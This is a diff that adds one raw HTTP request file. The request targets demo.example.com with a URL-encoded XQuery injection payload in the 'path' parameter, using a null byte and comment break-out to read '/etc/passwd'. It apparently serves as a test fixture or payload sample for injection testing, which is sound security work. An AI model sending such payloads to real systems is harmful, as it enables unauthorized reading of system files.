@@ -1,0 +1,4 @@
+GET /a?path=/*%00*/for%20$u%20in%20doc('/etc/passwd')%20return%20$u HTTP/1.1
+Host: demo.example.com
+Connection: close
+
